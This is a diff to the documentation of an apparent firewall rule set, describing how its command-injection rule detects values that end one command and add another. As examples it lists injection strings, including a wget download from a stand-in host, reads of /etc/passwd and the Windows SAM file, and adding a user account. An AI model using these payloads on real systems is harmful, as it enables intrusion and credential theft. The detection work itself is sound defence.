@@ -532,11 +532,17 @@ that `--paranoia 2` and up add are not read this way.
   with its space, which no shell reads as a substitution, and Python's `ord`
   and `chr` outside PHP and away from constants.
 
-**A separator and one command is an injection (coraza-crs 0.10.0).** `; id`,
-`& net user x y /add` or `&& type C:\Windows\repair\SAM` as a whole value is
-`CG-CODE-001`; CRS knows few of them. The value has to be nothing else, so a
-sentence, a line of a script or a table cell is not one (`breakout.go`). It does
-not apply to the command argument of a shell tool.
+**A value that ends a command and adds one is an injection (coraza-crs 0.11.0,
+[ADR-0090](adr/0090-command-injection-by-form.md)).** `127.0.0.1; wget
+http://evil/x`, `x$(id)`, `"; cat${IFS}/etc/passwd; "` or `%0Aid` in an argument is
+`CG-CODE-001`, whatever program is named. A small shell reader (`shellform.go`)
+looks for a separator, a line break or a substitution and for something a shell
+runs behind it, in each quoting and under each encoding. It does not read an
+argument that is declared as a command or a program (`command`, `script`, `code`
+and names that end in them) or the text of a file (`content`, `new_string`), and it
+leaves sentences and documents alone, except in an argument that holds one name,
+such as `host` or `path`. A command alone (`id`) breaks out of nothing and is not
+reported. A prompt or a reply is read only when it is one such line.
 
 The other rules of the set apply as before. What this costs is in the
 [known gaps](known-gaps.md#sql-and-code-written-whole-are-judged-by-what-an-injection-leaves-behind).
